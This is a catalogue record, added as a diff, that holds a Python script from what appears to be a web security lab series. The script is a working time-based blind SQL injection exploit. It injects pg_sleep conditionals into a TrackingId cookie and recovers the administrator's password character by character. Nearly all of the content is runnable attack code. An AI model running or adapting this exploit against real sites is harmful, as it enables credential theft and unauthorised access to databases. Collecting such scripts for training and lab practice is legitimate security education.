@@ -1,0 +1,19 @@
+id: wsa/sql-injection/lab-14/sqli-lab-14.py
+title: sqli-lab-14.py
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-14/sqli-lab-14.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/sql-injection/lab-14/sqli-lab-14.py
+source_license: GPL-3.0-or-later
+upstream_hash: 92348d7c05d3662b429d2f3d0d88da0731906e512ab7ab463331461392f07384
+ingest_hash: ddeee504c36910fcb2ccb96b17c8b1bcb97b7ed65a8ddfadc3b970f5f2a2634f
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# sqli-lab-14.py\n\n```python\nimport sys\nimport requests\nimport urllib3\nimport urllib\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef sqli_password(url):\n    password_extracted = \"\"\n    for i in range(1,21):\n        for j in range(32,126):\n            sql_payload = \"' || (select case when (username='administrator' and ascii(substring(password,%s,1))='%s') then pg_sleep(10) else pg_sleep(-1) end from users)--\" %(i,j)\n            sql_payload_encoded = urllib.parse.quote(sql_payload)\n            cookies = {'TrackingId': '4kvqBxnpvcbcGVXk' + sql_payload_encoded, 'session': 'EI9T2L5PowgzjIUPcILvNp7IoJPvjvPN'}\n            r = requests.get(url, cookies=cookies, verify=False, proxies=proxies)\n            if int(r.elapsed.total_seconds()) > 9:\n                password_extracted += chr(j)\n                sys.stdout.write('\\r' + password_extracted)\n                sys.stdout.flush()\n                break\n            else:\n                sys.stdout.write('\\r' + password_extracted + chr(j))\n                sys.stdout.flush()\n\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    url = sys.argv[1]\n    print(\"(+) Retreiving administrator password...\")\n    sqli_password(url) \n\nif __name__ == \"__main__\":\n    main()\n```"
